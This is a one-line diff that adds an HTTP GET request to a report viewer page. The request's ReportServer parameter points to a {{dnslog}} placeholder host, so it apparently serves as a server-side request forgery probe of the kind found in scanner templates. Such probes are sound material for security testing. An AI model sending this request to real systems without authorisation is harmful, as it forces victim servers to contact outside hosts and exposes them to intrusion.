@@ -1,0 +1,1 @@
+GET /WebForms/RptViewer.aspx?ReportServer=http://{{dnslog}}
